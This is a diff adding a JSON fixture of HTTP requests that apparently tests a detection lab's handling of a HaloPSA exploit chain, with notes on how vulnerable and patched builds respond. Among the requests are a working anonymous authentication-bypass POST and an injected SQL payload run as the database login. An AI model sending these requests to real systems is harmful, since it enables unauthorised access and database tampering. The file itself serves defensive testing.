@@ -1,0 +1,249 @@
+[
+ {
+  "group": "baseline",
+  "method": "GET",
+  "path": "/",
+  "ua": "Halo2Shell/1.6",
+  "data": "",
+  "content_type": "",
+  "headers": {},
+  "source": "127.0.1.1",
+  "note": "the HaloPSA sign-in page (the SPA shell); the API routes below are what the chain uses"
+ },
+ {
+  "group": "baseline",
+  "method": "GET",
+  "path": "/favicon.ico",
+  "ua": "Halo2Shell/1.6",
+  "data": "",
+  "content_type": "",
+  "headers": {},
+  "source": "127.0.1.2",
+  "note": "not shipped by this deployment: IIS's own 404 page, both arms"
+ },
+ {
+  "group": "baseline",
+  "method": "GET",
+  "path": "/robots.txt",
+  "ua": "Halo2Shell/1.6",
+  "data": "",
+  "content_type": "",
+  "headers": {},
+  "source": "127.0.1.3",
+  "note": "not shipped by this deployment: IIS's own 404 page, both arms"
+ },
+ {
+  "group": "baseline",
+  "method": "GET",
+  "path": "/api/InstanceInfo?include_mobile_info=true",
+  "ua": "Halo2Shell/1.6",
+  "data": "",
+  "content_type": "",
+  "headers": {},
+  "source": "127.0.1.4",
+  "note": "the anonymous build fingerprint the PoC's verify_build reads: app_name HaloPSA, app_version (the arm's own version) and database_version 2250 on both arms"
+ },
+ {
+  "group": "baseline",
+  "method": "GET",
+  "path": "/api/Tickets/43901",
+  "ua": "Halo2Shell/1.6",
+  "data": "",
+  "content_type": "",
+  "headers": {
+   "x-halo-api-key": "b7d9f4c2-31ae-4e58-9c6d-2f8a51e0c3b7"
+  },
+  "source": "127.0.1.5",
+  "note": "the authenticated agent read the entry's URI prefix also claims: /api/tickets carries no method, so this honest GET is answered inline too - the trade lab/papercut-160619 declares for its device_rpc_path prefix. It is a *negative* fixture for the uri_regex variant (the regex is anchored) and a live positive of the gateway prefix"
+ },
+ {
+  "group": "baseline",
+  "method": "GET",
+  "path": "/api/SetupTabGroup",
+  "ua": "Halo2Shell/1.6",
+  "data": "",
+  "content_type": "",
+  "headers": {},
+  "source": "127.0.1.6",
+  "note": "an authenticated-only endpoint left unauthenticated: 401 on both arms; the PoC uses it to confirm its temporary application was revoked (a still-live key answers 200)"
+ },
+ {
+  "group": "baseline",
+  "method": "GET",
+  "path": "/api/Tickets/43901",
+  "ua": "Halo2Shell/1.6",
+  "data": "",
+  "content_type": "",
+  "headers": {},
+  "source": "127.0.1.7",
+  "note": "the same read without a key: 401 on both arms - the GET surface never had the bypass; the declaration exists so a probe without headers gets the origin's real answer instead of a synthesized 404 (vnu's routes.json/probes contract only replays declared requests)"
+ },
+ {
+  "group": "baseline",
+  "method": "POST",
+  "path": "/api/EmailTemplate",
+  "ua": "Halo2Shell/1.6",
+  "data": "[{\"body_html\":\"$WORKFLOWPROGRESS\",\"html\":true,\"id\":4381,\"name\":\"HALOPSA-OP-TEMPLATE-deadbeef\",\"subject\":\"HALOPSA-OP\"}]",
+  "content_type": "application/json; charset=utf-8",
+  "headers": {},
+  "source": "127.0.1.8",
+  "note": "the same template post without a key: 401 on both arms (only the Slack-import POST had the bypass)"
+ },
+ {
+  "group": "baseline",
+  "method": "POST",
+  "path": "/api/EmailTemplate",
+  "ua": "Halo2Shell/1.6",
+  "data": "[{\"body_html\":\"$WORKFLOWPROGRESS\",\"html\":true,\"id\":4381,\"name\":\"HALOPSA-OP-TEMPLATE-deadbeef\",\"subject\":\"HALOPSA-OP\"}]",
+  "content_type": "application/json; charset=utf-8",
+  "headers": {
+   "x-halo-api-key": "b7d9f4c2-31ae-4e58-9c6d-2f8a51e0c3b7"
+  },
+  "source": "127.0.1.9",
+  "note": "the chain stages the disposal template with the stolen key: authenticated POST, 201 on both arms - the fix did not touch template CRUD"
+ },
+ {
+  "group": "baseline",
+  "method": "POST",
+  "path": "/api/FieldInfo?bulkresponse=true",
+  "ua": "Halo2Shell/1.6",
+  "data": "[{\"_testsql\":true,\"extratype\":2,\"id\":256,\"load_type\":0,\"name\":\"HALOPSA_OP_SQL\",\"sql_connection_type\":1,\"sqllookup\":\"SET NOCOUNT ON;\\nDECLARE @d nvarchar(max)=N'MERGE Device AS t USING (SELECT did FROM Device WHERE dinvno=N'''+N'HALOPSA-OP-deadbeef'+N''') AS s ON t.did=s.did WHEN MATCHED THEN DEL'+N'ETE;';\\nEXEC(@d);\\nIF EXISTS (SELECT 1 FROM Device WHERE dinvno=N'HALOPSA-OP-deadbeef') THROW 51000, N'HALOPSA cleanup incomplete', 1;\\nSELECT 1 AS id, N'dbo' AS display;\",\"type\":2}]",
+  "content_type": "application/json; charset=utf-8",
+  "headers": {},
+  "source": "127.0.1.10",
+  "note": "the same field read without a key: 401 on both arms"
+ },
+ {
+  "group": "baseline",
+  "method": "POST",
+  "path": "/api/FieldInfo?bulkresponse=true",
+  "ua": "Halo2Shell/1.6",
+  "data": "[{\"_testsql\":true,\"extratype\":2,\"id\":256,\"load_type\":0,\"name\":\"HALOPSA_OP_SQL\",\"sql_connection_type\":1,\"sqllookup\":\"SET NOCOUNT ON;\\nDECLARE @d nvarchar(max)=N'MERGE Device AS t USING (SELECT did FROM Device WHERE dinvno=N'''+N'HALOPSA-OP-deadbeef'+N''') AS s ON t.did=s.did WHEN MATCHED THEN DEL'+N'ETE;';\\nEXEC(@d);\\nIF EXISTS (SELECT 1 FROM Device WHERE dinvno=N'HALOPSA-OP-deadbeef') THROW 51000, N'HALOPSA cleanup incomplete', 1;\\nSELECT 1 AS id, N'dbo' AS display;\",\"type\":2}]",
+  "content_type": "application/json; charset=utf-8",
+  "headers": {
+   "x-halo-api-key": "b7d9f4c2-31ae-4e58-9c6d-2f8a51e0c3b7"
+  },
+  "source": "127.0.1.11",
+  "note": "the PoC's authenticated SQL primitive (_testsql): the vuln arm answers the field's sqllookup result ('dbo' - the app's own database login); the field never existed on the patched arm, which answers the empty field set. Not claimed by the entry: it is honest authenticated API traffic and the vendor's sqllookup WAF rule is deliberately not mirrored (lab/exploits/CVE-2026-160777/manifest.json names that as the omission)"
+ },
+ {
+  "group": "tickets_collection_post",
+  "method": "POST",
+  "path": "/api/Tickets",
+  "ua": "Halo2Shell/1.6",
+  "data": "[{\"contact\":\"k.rios\",\"details\":\"3rd floor\",\"impact\":3,\"notify_mobile_user\":true,\"site_id\":1,\"summary\":\"Printer offline\",\"urgency\":3}]",
+  "content_type": "application/json; charset=utf-8",
+  "headers": {
+   "x-halo-api-key": "b7d9f4c2-31ae-4e58-9c6d-2f8a51e0c3b7"
+  },
+  "source": "127.0.1.12",
+  "note": "the same endpoint called correctly (agent post with a valid API key, no import fields): 201 on both arms - the reason this row must be declared is that a route row whose target matches the entry's uri_regex has to be claimed by that variant (gen_store_entry.py's check_variants rule), and the gateway answers it inline as well"
+ },
+ {
+  "group": "email_template_preview_post",
+  "method": "POST",
+  "path": "/api/EmailTemplate/preview",
+  "ua": "Halo2Shell/1.6",
+  "data": "{\"id\":4381,\"ticket_to_preview\":43901}",
+  "content_type": "application/json; charset=utf-8",
+  "headers": {
+   "x-halo-api-key": "b7d9f4c2-31ae-4e58-9c6d-2f8a51e0c3b7"
+  },
+  "source": "127.0.1.13",
+  "note": "the chain's second stage, called the way the PoC calls it (with X-Halo-Api-Key, the temporary admin key): 200 on both arms - the vuln arm's render still carries the staged template's SQL output, the patched arm renders the stored template unchanged"
+ },
+ {
+  "group": "email_template_preview_post",
+  "method": "POST",
+  "path": "/api/EmailTemplate/preview",
+  "ua": "Halo2Shell/1.6",
+  "data": "{\"id\":4381,\"ticket_to_preview\":43901}",
+  "content_type": "application/json; charset=utf-8",
+  "headers": {},
+  "source": "127.0.1.14",
+  "note": "the same preview without a key: 401 on both arms (the PoC only ever reaches it with the key the SQL step minted; lab/apps/halo.md corrects this lane's first plan, which had the vuln arm answering this anonymously with 200)"
+ },
+ {
+  "group": "email_template_preview_post",
+  "method": "POST",
+  "path": "/api/EmailTemplate/preview",
+  "ua": "Halo2Shell/1.6",
+  "data": "{\"id\":4381,\"ticket_to_preview\":43901}",
+  "content_type": "application/json; charset=utf-8",
+  "headers": {
+   "x-halo-api-key": "00000000-0000-4000-8000-000000000000"
+  },
+  "source": "127.0.1.15",
+  "note": "preview with a *revoked* key (the PoC revokes its temporary application at the end of a run): 401 on both arms - the same 401 the anonymous call gets, proving 401 here means'no valid key', not 'endpoint missing'"
+ },
+ {
+  "group": "tickets_collection_post,slack_import_body",
+  "method": "POST",
+  "path": "/api/Tickets",
+  "ua": "Halo2Shell/1.6",
+  "data": "[{\"_importtype\":\"slack\",\"_isimport\":true,\"_validate_only\":true,\"details\":\"controlled operator-chain fixture\",\"impact\":1,\"summary\":\"HALOPSA-OP-LOOKAHEAD-deadbeef\",\"urgency\":1}]",
+  "content_type": "application/json; charset=utf-8",
+  "headers": {
+   "x-halo-api-key": "b7d9f4c2-31ae-4e58-9c6d-2f8a51e0c3b7"
+  },
+  "source": "127.0.1.16",
+  "note": "the authenticated twin of the PoC's lookahead call: same body, WITH the key the SQL step minted - 201 on both arms too (the patched build serves correctly-authenticated import posts; it only stopped serving them anonymously)"
+ },
+ {
+  "group": "tickets_collection_post,slack_import_body",
+  "method": "POST",
+  "path": "/api/Tickets",
+  "ua": "Halo2Shell/1.6",
+  "data": "[{\"_importtype\":\"slack\",\"_isimport\":true,\"_validate_only\":true,\"details\":\"controlled operator-chain fixture\",\"impact\":1,\"summary\":\"HALOPSA-OP-LOOKAHEAD-deadbeef\",\"urgency\":1}]",
+  "content_type": "application/json; charset=utf-8",
+  "headers": {},
+  "source": "127.0.1.17",
+  "note": "THE bypass (the CVE itself): the anonymous Slack-import validation post - in the vulnerable build the body's _isimport/_importtype=slack flags answer 201 with a created ticket; the fix makes the endpoint demand a valid key for every request shape and this exact request now gets 401 'Authorization has been denied for this request.'"
+ },
+ {
+  "group": "tickets_collection_post,slack_import_body",
+  "method": "POST",
+  "path": "/api/Tickets?includeallwarnings=true",
+  "ua": "Halo2Shell/1.6",
+  "data": "[{\"_dont_fire_automations\":true,\"_importtype\":\"slack\",\"_isimport\":true,\"_prevent_outgoing\":true,\"details\":\"controlled operator-chain SQL step\",\"extra_actions\":[{\"action_systemid\":128,\"new_asset\":{\"_donotvalidate\":true,\"_ignore_mandatory\":true,\"assettype_id\":1,\"do_not_apply_template_in_the_api\":true,\"fields\":[{\"access_level\":0,\"extratype\":2,\"id\":999999,\"load_type\":0,\"name\":\"HALOPSA_OP_SQL\",\"sql_connection_type\":1,\"sqllookup\":\"SET NOCOUNT ON;\\nDECLARE @d nvarchar(max)=N'MERGE Device AS t USING (SELECT did FROM Device WHERE dinvno=N'''+N'HALOPSA-OP-deadbeef'+N''') AS s ON t.did=s.did WHEN MATCHED THEN DEL'+N'ETE;';\\nEXEC(@d);\\nIF EXISTS (SELECT 1 FROM Device WHERE dinvno=N'HALOPSA-OP-deadbeef') THROW 51000, N'HALOPSA cleanup incomplete', 1;\\nSELECT 1 AS id, N'dbo' AS display;\",\"typeinfo_id\":999999,\"validate\":\"V\",\"value\":\"1\"}],\"inactive\":true,\"inventory_number\":\"HALOPSA-OP-deadbeef\",\"site_id\":1},\"note_html\":\"controlled\",\"outcome\":\"Controlled operator SQL\"},{\"new_ticket\":{\"_novalidate\":true,\"deleted\":true,\"details\":\"cleanup\",\"id\":43901,\"summary\":\"cleanup\"},\"note_html\":\"cleanup\",\"outcome\":\"Fixture cleanup\"}],\"impact\":1,\"sendack\":false,\"summary\":\"HALOPSA-OP-deadbeef\",\"urgency\":1}]",
+  "content_type": "application/json; charset=utf-8",
+  "headers": {},
+  "source": "127.0.1.18",
+  "note": "THE REFERENCE REQUEST (the PoC's asset_action_sql call): the action-bearing anonymous post whose extra_actions[].new_asset.fields[0].sqllookup the vulnerable build executes as the database login (the response itself carries no SQL output - the SQL's result surfaces through the FieldInfo row above and the preview below); patched: the same 401"
+ },
+ {
+  "group": "after",
+  "method": "POST",
+  "path": "/api/Tickets",
+  "ua": "Halo2Shell/1.6",
+  "data": "[{\"_importtype\":\"slack\",\"_isimport\":true,\"_validate_only\":true,\"details\":\"controlled operator-chain fixture\",\"impact\":1,\"summary\":\"HALOPSA-OP-LOOKAHEAD-deadbeef\",\"urgency\":1}]",
+  "content_type": "application/json; charset=utf-8",
+  "headers": {
+   "x-halo-api-key": "b7d9f4c2-31ae-4e58-9c6d-2f8a51e0c3b7"
+  },
+  "source": "127.0.1.1",
+  "note": "after the drain: the exploit request again from the now-claimed address; the rule still matches, so the answer comes from the detection profile rather than from the origin"
+ },
+ {
+  "group": "after",
+  "method": "GET",
+  "path": "/",
+  "ua": "Halo2Shell/1.6",
+  "data": "",
+  "content_type": "",
+  "headers": {},
+  "source": "127.0.1.1",
+  "note": "after the drain: a path the entry says nothing about, from the claimed address - the map now holds 127.0.1.1, so this is answered by the quarantined profile (a drip), not by the vhost"
+ },
+ {
+  "group": "after",
+  "method": "GET",
+  "path": "/favicon.ico",
+  "ua": "Halo2Shell/1.6",
+  "data": "",
+  "content_type": "",
+  "headers": {},
+  "source": "127.0.1.2",
+  "note": "after the drain: an unclaimed address still gets the origin's own answer for /favicon.ico - the control side of the deployment record, proving the claim written for 127.0.1.1 did not spread to every source"
+ }
+]
